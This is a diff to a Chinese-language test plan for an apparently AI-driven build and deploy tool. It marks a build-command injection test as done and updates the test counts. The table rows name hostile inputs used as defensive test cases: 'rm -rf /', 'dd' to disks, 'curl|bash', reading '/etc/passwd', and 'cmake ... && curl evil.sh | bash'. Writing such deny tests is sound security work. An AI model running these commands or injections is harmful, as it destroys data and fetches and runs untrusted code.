@@ -53,7 +53,7 @@
 | T-4.5 | `rm -rf /` / `dd of=/dev/sd*` / `curl|bash` 永远 deny | — | `tests/unit/test_policy_deny.py`（已有） | ✅ |
 | T-4.6 | `scp_put(local_src="/etc/passwd")` 在 `profile.root="/home/user/project"` 时返回 `workspace_denied`（源路径越界拦截） | P0-9 | `tests/unit/test_scp_put_source_path.py` | ✅ |
 | T-4.7 | `deploy_ssh` 的 `target_dir` 含 `;` 时，远程 shell 不执行注入部分（`shlex.quote` 生效） | P0-11 | `tests/unit/test_deploy_ssh_target_dir_injection.py` | ✅ |
-| T-4.8 | `CMakeAdapter(command="cmake --build build && curl evil.sh | bash")` 被 policy deny（或 `shell=True` 被移除，`&&` 不被执行） | P1-15 | 待新增 `tests/unit/test_build_command_injection.py` | ⬜ |
+| T-4.8 | `CMakeAdapter(command="cmake --build build && curl evil.sh | bash")` 被 policy deny（或 `shell=True` 被移除，`&&` 不被执行） | P1-15 | `tests/unit/test_build_command_injection.py`（7 条：4 元字符拒绝 + argv 列表 + 引号失败 + steps 保护） | ✅ |
 | T-4.9 | `policy.default_project_policy_path(project_root)` 返回路径不在 `project_root` 下；`aiflow policy set --scope project` 后 `project_root` 下无 `.aiflow/` | P0-12 | `tests/unit/test_policy_project_path_no_trace.py` | ✅ |
 
 ---
@@ -93,11 +93,11 @@
 | 无痕 | `test_no_trace_init.py`、`test_no_trace_doctor.py`、`test_clean_purge.py`、`test_default_db_path.py`（T-1.5 合并入 T-1.1） | 无 | 0 条 |
 | 副作用幂等 | `test_retry_restore.py`（部分）、`test_apply_patch_rollback.py`（T-2.1）、`test_text_patch_atomic.py`（T-2.2）、`test_deploy_ssh_atomic.py`（T-2.3）、`test_retry_isolation.py`（T-2.4）、`test_lock_heartbeat.py`（T-2.5）、`test_node_timeout.py`（T-2.6） | 无 | 0 条 |
 | token 预算 | `test_token_budget_resolve.py`（仅预算解析）、`test_token_budget_wiring.py`（T-3.1）、`test_token_budget_zero.py`（T-3.3） | T-3.2 | 1 条 |
-| 安全 | `test_policy_deny.py`、`test_workspace_deny.py`、`test_gdb_attach_injection.py`、`test_scp_put_prefix_bypass.py`、`test_ssh_run_ask_blocked.py`、`test_scp_put_source_path.py`、`test_deploy_ssh_target_dir_injection.py`、`test_policy_project_path_no_trace.py` | T-4.8 | 1 条 |
+| 安全 | `test_policy_deny.py`、`test_workspace_deny.py`、`test_gdb_attach_injection.py`、`test_scp_put_prefix_bypass.py`、`test_ssh_run_ask_blocked.py`、`test_scp_put_source_path.py`、`test_deploy_ssh_target_dir_injection.py`、`test_policy_project_path_no_trace.py`、`test_build_command_injection.py` | 无 | 0 条 |
 | 契约 | `test_gate.py`（仅 schema 定义）、`test_mcu_workflow_order.py`（T-5.8）、`test_submit_gate_validation.py`（T-5.1）、`test_gate_type_semantic.py`（T-5.9）、`test_workflow_requires.py`（T-5.2）、`test_jlink_returncode.py`（T-5.4）、`test_vision_quality_enforcement.py`（T-5.3） | T-5.5 ~ T-5.7 | 3 条 |
 | 认知层 | `test_llm.py`、`test_retrieve.py`、`test_classify_prompt_rules.py`（T-6.5）、`test_classify_symptom_schema.py`（T-6.1/T-6.2）、`test_retrieve_rag_fallback_warning.py`（T-6.3） | T-6.4 | 1 条 |
 
-**总计 37 条测试断言：31 条已实现，6 条待新增。**
+**总计 37 条测试断言：32 条已实现，5 条待新增。**
 
 ---
 
@@ -111,4 +111,4 @@
 
 ---
 
-_最后更新：2026-11-16｜P1-17 完成（组 C2 第 2 条，组 C2 收尾）：§5 T-5.3 状态 ⬜→✅、断言描述对齐实际（`test_vision_quality_enforcement.py` 4 条已落地，方案 A：oscilloscope → 任何 conclusive 强制降级为 suggestive）；§7 契约已有测试补 T-5.3、待新增缺口 4→3 条（剩 T-5.5~T-5.7）、总计 37 条不变、31 已实现、6 待新增。上一版（P1-13 完成，组 C2 第 1 条）：§5 T-5.4 状态 ⬜→✅（`test_jlink_returncode.py` 4 条）、§7 契约补 T-5.4、缺口 5→4、30 已实现、7 待新增。历史：P1-12 完成；P1-4 完成；P1-5 完成；P1-10 §5 T-5.2；P1-9 §5 T-5.9；P1-8 T-5.1；P1-3 §2 T-2.6。_
+_最后更新：2026-11-17｜P1-15 完成（组 D1 第 1 条）：§4 T-4.8 状态 ⬜→✅（`test_build_command_injection.py` 7 条：4 元字符拒绝 + argv 列表 + 引号失败 + steps 保护）、描述对齐实际（方案 A+：去 shell=True + shlex.split + 元字符拒绝）；§7 安全已有测试补 `test_build_command_injection.py`、待新增缺口 1→0 条、总计 37 条不变、32 已实现、5 待新增。上一版（P1-17 完成）：§5 T-5.3 状态 ⬜→✅、§7 契约补 T-5.3、缺口 4→3、31 已实现、6 待新增。历史：P1-13 完成；P1-12 完成；P1-4 完成；P1-5 完成；P1-10 §5 T-5.2；P1-9 §5 T-5.9；P1-8 T-5.1；P1-3 §2 T-2.6。_
